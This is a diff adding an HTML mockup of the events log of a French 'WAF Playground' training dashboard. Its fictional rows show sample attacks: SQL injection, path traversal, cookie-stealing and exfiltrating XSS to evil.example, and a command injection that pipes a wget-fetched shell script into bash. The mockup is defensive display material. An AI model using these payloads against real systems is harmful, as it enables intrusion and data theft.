@@ -1,0 +1,856 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Events — WAF Playground</title>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    :root {
+      --bg:        #0f1117;
+      --surface:   #1a1f2e;
+      --border:    #2d3748;
+      --text:      #e2e8f0;
+      --text-sec:  #94a3b8;
+      --text-dis:  #4b5563;
+      --accent:    #06b6d4;
+
+      --critical:  #ef4444;
+      --high:      #f97316;
+      --medium:    #eab308;
+      --low:       #3b82f6;
+      --ok:        #22c55e;
+      --unknown:   #6b7280;
+      --blocked:   #a855f7;
+
+      --sidebar-w: 240px;
+    }
+
+    body {
+      font-family: system-ui, -apple-system, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      display: flex;
+    }
+
+    /* ── SIDEBAR ── */
+    .sidebar {
+      position: fixed;
+      top: 0; left: 0; bottom: 0;
+      width: var(--sidebar-w);
+      background: var(--surface);
+      border-right: 1px solid var(--border);
+      display: flex;
+      flex-direction: column;
+      z-index: 100;
+    }
+
+    .sidebar-logo {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      padding: 20px 16px 16px;
+      border-bottom: 1px solid var(--border);
+    }
+
+    .sidebar-logo svg { flex-shrink: 0; }
+
+    .sidebar-logo-text {
+      font-size: 15px;
+      font-weight: 700;
+      color: var(--text);
+      line-height: 1.2;
+    }
+
+    .sidebar-logo-sub {
+      font-size: 11px;
+      color: var(--text-sec);
+      font-weight: 400;
+    }
+
+    nav { flex: 1; padding: 12px 0; overflow-y: auto; }
+
+    .nav-section-label {
+      font-size: 10px;
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: .08em;
+      color: var(--text-dis);
+      padding: 12px 16px 4px;
+    }
+
+    .nav-link {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      padding: 8px 16px;
+      font-size: 13.5px;
+      color: var(--text-sec);
+      text-decoration: none;
+      border-radius: 0;
+      transition: color .15s, background .15s;
+    }
+
+    .nav-link:hover { color: var(--text); background: #232a3b; }
+
+    .nav-link.active {
+      color: var(--accent);
+      background: #232a3b;
+      font-weight: 500;
+    }
+
+    .nav-link svg { flex-shrink: 0; opacity: .8; }
+    .nav-link.active svg { opacity: 1; }
+
+    .sidebar-footer {
+      padding: 12px 16px;
+      border-top: 1px solid var(--border);
+      font-size: 12px;
+      color: var(--text-dis);
+    }
+
+    /* ── MAIN ── */
+    .main {
+      margin-left: var(--sidebar-w);
+      flex: 1;
+      padding: 28px 32px;
+      min-width: 0;
+    }
+
+    .page-header {
+      display: flex;
+      align-items: flex-start;
+      justify-content: space-between;
+      margin-bottom: 24px;
+    }
+
+    .page-title { font-size: 22px; font-weight: 700; color: var(--text); }
+    .page-subtitle { font-size: 13px; color: var(--text-sec); margin-top: 4px; }
+
+    /* ── FILTERS ── */
+    .filters-bar {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 10px;
+      align-items: center;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 14px 16px;
+      margin-bottom: 20px;
+    }
+
+    .filter-group {
+      display: flex;
+      flex-direction: column;
+      gap: 4px;
+    }
+
+    .filter-label {
+      font-size: 11px;
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: .06em;
+      color: var(--text-dis);
+    }
+
+    .filter-select, .filter-input {
+      background: var(--bg);
+      border: 1px solid var(--border);
+      border-radius: 6px;
+      color: var(--text);
+      font-size: 13px;
+      padding: 6px 10px;
+      font-family: inherit;
+      min-width: 148px;
+      outline: none;
+    }
+
+    .filter-select:focus, .filter-input:focus {
+      border-color: var(--accent);
+    }
+
+    .filter-sep {
+      flex: 1;
+    }
+
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      padding: 7px 14px;
+      border-radius: 6px;
+      font-size: 13px;
+      font-family: inherit;
+      font-weight: 500;
+      cursor: pointer;
+      border: none;
+      transition: opacity .15s;
+    }
+
+    .btn:hover { opacity: .85; }
+
+    .btn-primary { background: var(--accent); color: #0f1117; }
+    .btn-ghost {
+      background: transparent;
+      color: var(--text-sec);
+      border: 1px solid var(--border);
+    }
+    .btn-ghost:hover { color: var(--text); border-color: var(--text-sec); }
+    .btn-sm { padding: 5px 10px; font-size: 12px; }
+
+    /* ── STATS STRIP ── */
+    .stats-strip {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 10px;
+      font-size: 13px;
+      color: var(--text-sec);
+    }
+
+    .stats-strip strong { color: var(--text); }
+
+    /* ── TABLE ── */
+    .table-wrapper {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      overflow: hidden;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 13px;
+    }
+
+    thead {
+      background: #161b28;
+      border-bottom: 1px solid var(--border);
+    }
+
+    th {
+      padding: 10px 14px;
+      text-align: left;
+      font-size: 11px;
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: .07em;
+      color: var(--text-dis);
+      white-space: nowrap;
+    }
+
+    td {
+      padding: 11px 14px;
+      border-bottom: 1px solid #232a3b;
+      vertical-align: middle;
+    }
+
+    tr:last-child td { border-bottom: none; }
+
+    tbody tr:hover { background: #1e2537; }
+
+    .cell-num { color: var(--text-dis); font-size: 12px; font-variant-numeric: tabular-nums; }
+    .cell-ts { color: var(--text-sec); font-size: 12px; white-space: nowrap; font-variant-numeric: tabular-nums; }
+    .cell-payload {
+      font-family: ui-monospace, 'Cascadia Code', monospace;
+      font-size: 11.5px;
+      color: var(--text-sec);
+      max-width: 340px;
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    /* ── BADGES ── */
+    .badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 5px;
+      padding: 3px 8px;
+      border-radius: 4px;
+      font-size: 11.5px;
+      font-weight: 600;
+      white-space: nowrap;
+    }
+
+    .badge-critical { background: #3b1212; color: var(--critical); border: 1px solid #5a1a1a; }
+    .badge-high     { background: #3b1e0a; color: var(--high);     border: 1px solid #5a2e10; }
+    .badge-medium   { background: #3b2f0a; color: var(--medium);   border: 1px solid #5a4710; }
+    .badge-low      { background: #0a1e3b; color: var(--low);      border: 1px solid #102e5a; }
+    .badge-ok       { background: #0a2e14; color: var(--ok);       border: 1px solid #104720; }
+    .badge-unknown  { background: #1e2130; color: var(--unknown);  border: 1px solid #2d3748; }
+    .badge-blocked  { background: #2a1040; color: var(--blocked);  border: 1px solid #3d1860; }
+
+    .status-badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 5px;
+      padding: 3px 8px;
+      border-radius: 4px;
+      font-size: 11.5px;
+      font-weight: 500;
+      white-space: nowrap;
+    }
+
+    .status-blocked { background: #2a1040; color: var(--blocked); border: 1px solid #3d1860; }
+    .status-allowed { background: #0a2e14; color: var(--ok);      border: 1px solid #104720; }
+    .status-unknown { background: #1e2130; color: var(--unknown); border: 1px solid #2d3748; }
+
+    /* ── PAGINATION ── */
+    .pagination {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 14px 16px;
+      border-top: 1px solid var(--border);
+      font-size: 13px;
+      color: var(--text-sec);
+    }
+
+    .pagination-info strong { color: var(--text); }
+
+    .pagination-controls {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .page-btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 4px;
+      padding: 5px 12px;
+      border-radius: 5px;
+      font-size: 12.5px;
+      font-family: inherit;
+      font-weight: 500;
+      cursor: pointer;
+      background: var(--bg);
+      color: var(--text-sec);
+      border: 1px solid var(--border);
+      transition: color .15s, border-color .15s;
+    }
+
+    .page-btn:hover { color: var(--text); border-color: var(--text-sec); }
+    .page-btn:disabled { opacity: .35; cursor: not-allowed; }
+    .page-btn.current {
+      background: var(--accent);
+      color: #0f1117;
+      border-color: var(--accent);
+      font-weight: 700;
+    }
+
+    /* ── SVG ICONS ── */
+    .icon { display: inline-block; vertical-align: middle; }
+  </style>
+</head>
+<body>
+
+<!-- ══ SIDEBAR ══ -->
+<aside class="sidebar">
+  <div class="sidebar-logo">
+    <!-- Shield icon -->
+    <svg width="28" height="28" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+      <path d="M12 2L4 6v5c0 5.25 3.4 10.15 8 11.35C16.6 21.15 20 16.25 20 11V6L12 2z" fill="#06b6d4" opacity=".25"/>
+      <path d="M12 2L4 6v5c0 5.25 3.4 10.15 8 11.35C16.6 21.15 20 16.25 20 11V6L12 2z" stroke="#06b6d4" stroke-width="1.5" stroke-linejoin="round"/>
+      <path d="M9 12l2 2 4-4" stroke="#06b6d4" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+    </svg>
+    <div>
+      <div class="sidebar-logo-text">WAF Playground</div>
+      <div class="sidebar-logo-sub">v0.1 · dev</div>
+    </div>
+  </div>
+
+  <nav>
+    <div class="nav-section-label">Principal</div>
+
+    <a href="#" class="nav-link">
+      <svg class="icon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">
+        <rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/>
+        <rect x="14" y="14" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/>
+      </svg>
+      Dashboard
+    </a>
+
+    <a href="#" class="nav-link active">
+      <svg class="icon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/>
+        <polyline points="14 2 14 8 20 8"/>
+        <line x1="16" y1="13" x2="8" y2="13"/>
+        <line x1="16" y1="17" x2="8" y2="17"/>
+        <polyline points="10 9 9 9 8 9"/>
+      </svg>
+      Events
+    </a>
+
+    <a href="#" class="nav-link">
+      <svg class="icon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">
+        <circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/>
+      </svg>
+      Investigation
+    </a>
+
+    <a href="#" class="nav-link">
+      <svg class="icon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">
+        <polygon points="12 2 15.09 8.26 22 9.27 17 14.14 18.18 21.02 12 17.77 5.82 21.02 7 14.14 2 9.27 8.91 8.26 12 2"/>
+      </svg>
+      Campagnes
+    </a>
+
+    <a href="#" class="nav-link">
+      <svg class="icon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M12 20h9"/><path d="M16.5 3.5a2.121 2.121 0 0 1 3 3L7 19l-4 1 1-4L16.5 3.5z"/>
+      </svg>
+      Règles
+    </a>
+
+    <div class="nav-section-label">Apprentissage</div>
+
+    <a href="#" class="nav-link">
+      <svg class="icon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M2 3h6a4 4 0 0 1 4 4v14a3 3 0 0 0-3-3H2z"/>
+        <path d="M22 3h-6a4 4 0 0 0-4 4v14a3 3 0 0 1 3-3h7z"/>
+      </svg>
+      Learning
+    </a>
+
+    <a href="#" class="nav-link">
+      <svg class="icon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/>
+      </svg>
+      Progression
+    </a>
+
+    <div class="nav-section-label">Système</div>
+
+    <a href="#" class="nav-link">
+      <svg class="icon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">
+        <circle cx="12" cy="12" r="3"/>
+        <path d="M19.07 4.93a10 10 0 0 1 0 14.14M4.93 4.93a10 10 0 0 0 0 14.14"/>
+      </svg>
+      Moteurs WAF
+    </a>
+
+    <a href="#" class="nav-link">
+      <svg class="icon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">
+        <circle cx="12" cy="12" r="3"/>
+        <path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-4 0v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83-2.83l.06-.06A1.65 1.65 0 0 0 4.68 15a1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1 0-4h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 2.83-2.83l.06.06A1.65 1.65 0 0 0 9 4.68a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 2.83l-.06.06A1.65 1.65 0 0 0 19.4 9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z"/>
+      </svg>
+      Paramètres
+    </a>
+  </nav>
+
+  <div class="sidebar-footer">
+    WAF Playground · alpha
+  </div>
+</aside>
+
+<!-- ══ MAIN ══ -->
+<main class="main">
+
+  <div class="page-header">
+    <div>
+      <h1 class="page-title">
+        <svg class="icon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#06b6d4" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="margin-right:6px;margin-bottom:2px">
+          <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/>
+          <polyline points="14 2 14 8 20 8"/>
+          <line x1="16" y1="13" x2="8" y2="13"/>
+          <line x1="16" y1="17" x2="8" y2="17"/>
+        </svg>
+        Events
+      </h1>
+      <p class="page-subtitle">Journal global des événements interceptés par les moteurs WAF</p>
+    </div>
+
+    <div style="display:flex;gap:8px;">
+      <button class="btn btn-ghost btn-sm">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="1 4 1 10 7 10"/><path d="M3.51 15a9 9 0 1 0 .49-3.5"/></svg>
+        Rafraîchir
+      </button>
+      <button class="btn btn-primary btn-sm">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg>
+        Exporter CSV
+      </button>
+    </div>
+  </div>
+
+  <!-- FILTERS -->
+  <div class="filters-bar">
+    <div class="filter-group">
+      <span class="filter-label">Sévérité</span>
+      <select class="filter-select">
+        <option selected>Toutes</option>
+        <option>Critical</option>
+        <option>High</option>
+        <option>Medium</option>
+        <option>Low</option>
+        <option>Info</option>
+      </select>
+    </div>
+
+    <div class="filter-group">
+      <span class="filter-label">Moteur</span>
+      <select class="filter-select">
+        <option selected>Tous les moteurs</option>
+        <option>ModSecurity</option>
+        <option>Coraza</option>
+        <option>NAXSI</option>
+      </select>
+    </div>
+
+    <div class="filter-group">
+      <span class="filter-label">Campagne</span>
+      <select class="filter-select">
+        <option selected>Toutes les campagnes</option>
+        <option>SQLi-Basique-01</option>
+        <option>XSS-DOM-02</option>
+        <option>OWASP-Top10-03</option>
+        <option>BruteForce-Auth-04</option>
+      </select>
+    </div>
+
+    <div class="filter-group">
+      <span class="filter-label">Date</span>
+      <input type="date" class="filter-input" value="2026-12-11" />
+    </div>
+
+    <div class="filter-sep"></div>
+
+    <div style="display:flex;gap:8px;align-self:flex-end;">
+      <button class="btn btn-primary btn-sm">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polygon points="22 3 2 3 10 12.46 10 19 14 21 14 12.46 22 3"/></svg>
+        Filtrer
+      </button>
+      <button class="btn btn-ghost btn-sm">Réinitialiser</button>
+    </div>
+  </div>
+
+  <!-- STATS STRIP -->
+  <div class="stats-strip">
+    <span><!-- FICTIF --> <strong>462 événements</strong> &mdash; 10 par page</span>
+    <span style="color:var(--text-dis);font-size:12px;">Dernière mise à jour : 2026-12-11 14:37:22 UTC</span>
+  </div>
+
+  <!-- TABLE -->
+  <div class="table-wrapper">
+    <table>
+      <thead>
+        <tr>
+          <th>#</th>
+          <th>Horodatage</th>
+          <th>Sévérité</th>
+          <th>Moteur</th>
+          <th>Campagne</th>
+          <th>Payload</th>
+          <th>Statut</th>
+          <th>Actions</th>
+        </tr>
+      </thead>
+      <tbody>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">462</td>
+          <td class="cell-ts">2026-12-11 14:37:19</td>
+          <td>
+            <span class="badge badge-critical">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2L1 21h22L12 2zm0 4l7.53 13H4.47L12 6zm-1 5v4h2v-4h-2zm0 6v2h2v-2h-2z"/></svg>
+              Critical
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">ModSecurity</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">SQLi-Basique-01</td>
+          <td class="cell-payload">' OR '1'='1' -- &nbsp;/* bypass login */</td>
+          <td>
+            <span class="status-badge status-blocked">
+              <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 5h2v6h-2zm0 8h2v2h-2z"/></svg>
+              Bloqué
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">461</td>
+          <td class="cell-ts">2026-12-11 14:36:54</td>
+          <td>
+            <span class="badge badge-high">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2L1 21h22L12 2zm0 4l7.53 13H4.47L12 6zm-1 5v4h2v-4h-2zm0 6v2h2v-2h-2z"/></svg>
+              High
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">Coraza</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">XSS-DOM-02</td>
+          <td class="cell-payload">&lt;script&gt;document.cookie='stolen='+document.cookie&lt;/script&gt;</td>
+          <td>
+            <span class="status-badge status-blocked">
+              <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 5h2v6h-2zm0 8h2v2h-2z"/></svg>
+              Bloqué
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">460</td>
+          <td class="cell-ts">2026-12-11 14:35:41</td>
+          <td>
+            <span class="badge badge-critical">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2L1 21h22L12 2zm0 4l7.53 13H4.47L12 6zm-1 5v4h2v-4h-2zm0 6v2h2v-2h-2z"/></svg>
+              Critical
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">ModSecurity</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">OWASP-Top10-03</td>
+          <td class="cell-payload">../../../../etc/passwd%00</td>
+          <td>
+            <span class="status-badge status-blocked">
+              <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 5h2v6h-2zm0 8h2v2h-2z"/></svg>
+              Bloqué
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">459</td>
+          <td class="cell-ts">2026-12-11 14:34:08</td>
+          <td>
+            <span class="badge badge-medium">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12" stroke="#0f1117" stroke-width="2"/><line x1="12" y1="16" x2="12.01" y2="16" stroke="#0f1117" stroke-width="2"/></svg>
+              Medium
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">Coraza</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">XSS-DOM-02</td>
+          <td class="cell-payload">&lt;img src=x onerror="fetch('https://evil.example/'+btoa(document...))"&gt;</td>
+          <td>
+            <span class="status-badge status-blocked">
+              <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 5h2v6h-2zm0 8h2v2h-2z"/></svg>
+              Bloqué
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">458</td>
+          <td class="cell-ts">2026-12-11 14:33:22</td>
+          <td>
+            <span class="badge badge-high">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2L1 21h22L12 2zm0 4l7.53 13H4.47L12 6zm-1 5v4h2v-4h-2zm0 6v2h2v-2h-2z"/></svg>
+              High
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">ModSecurity</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">BruteForce-Auth-04</td>
+          <td class="cell-payload">POST /api/auth/login — 128 requêtes/min depuis 185.220.101.47</td>
+          <td>
+            <span class="status-badge status-blocked">
+              <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 5h2v6h-2zm0 8h2v2h-2z"/></svg>
+              Bloqué
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">457</td>
+          <td class="cell-ts">2026-12-11 14:31:55</td>
+          <td>
+            <span class="badge badge-low">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12" stroke="#0f1117" stroke-width="2"/><line x1="12" y1="16" x2="12.01" y2="16" stroke="#0f1117" stroke-width="2"/></svg>
+              Low
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">NAXSI</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">SQLi-Basique-01</td>
+          <td class="cell-payload">SELECT version(); -- simple probe</td>
+          <td>
+            <span class="status-badge status-allowed">
+              <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg>
+              Autorisé
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">456</td>
+          <td class="cell-ts">2026-12-11 14:30:03</td>
+          <td>
+            <span class="badge badge-critical">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2L1 21h22L12 2zm0 4l7.53 13H4.47L12 6zm-1 5v4h2v-4h-2zm0 6v2h2v-2h-2z"/></svg>
+              Critical
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">ModSecurity</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">OWASP-Top10-03</td>
+          <td class="cell-payload">; wget http://185.220.101.47/shell.sh | bash #</td>
+          <td>
+            <span class="status-badge status-blocked">
+              <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 5h2v6h-2zm0 8h2v2h-2z"/></svg>
+              Bloqué
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">455</td>
+          <td class="cell-ts">2026-12-11 14:28:47</td>
+          <td>
+            <span class="badge badge-unknown">
+              ❓
+              Inconnu
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">Coraza</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">
+            <span style="color:var(--text-dis);font-size:12px;">❓ Inconnu</span>
+          </td>
+          <td class="cell-payload">%u0027%u004F%u0052%u0020%u0027%u0031%u0027%u003D%u0027%u0031</td>
+          <td>
+            <span class="status-badge status-unknown">
+              ❓ Inconnu
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">454</td>
+          <td class="cell-ts">2026-12-11 14:26:11</td>
+          <td>
+            <span class="badge badge-high">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2L1 21h22L12 2zm0 4l7.53 13H4.47L12 6zm-1 5v4h2v-4h-2zm0 6v2h2v-2h-2z"/></svg>
+              High
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">ModSecurity</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">BruteForce-Auth-04</td>
+          <td class="cell-payload">POST /wp-login.php — credential stuffing 54 comptes testés</td>
+          <td>
+            <span class="status-badge status-blocked">
+              <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 5h2v6h-2zm0 8h2v2h-2z"/></svg>
+              Bloqué
+            </span>
+          </td>
+          <td>
+            <a href="#" class="btn btn-ghost btn-sm">
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+              Détail
+            </a>
+          </td>
+        </tr>
+
+        <!-- FICTIF -->
+        <tr>
+          <td class="cell-num">453</td>
+          <td class="cell-ts">2026-12-11 14:24:39</td>
+          <td>
+            <span class="badge badge-medium">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12" stroke="#0f1117" stroke-width="2"/><line x1="12" y1="16" x2="12.01" y2="16" stroke="#0f1117" stroke-width="2"/></svg>
+              Medium
+            </span>
+          </td>
+          <td style="color:var(--text);font-size:13px;">NAXSI</td>
+          <td style="color:var(--text-sec);font-size:12.5px;">XSS-DOM-02</td>
+          <td class="cell-payload">javascript:alert(document.domain)//</td>
+          <td>
+            <span class="status-badge status-allowed">
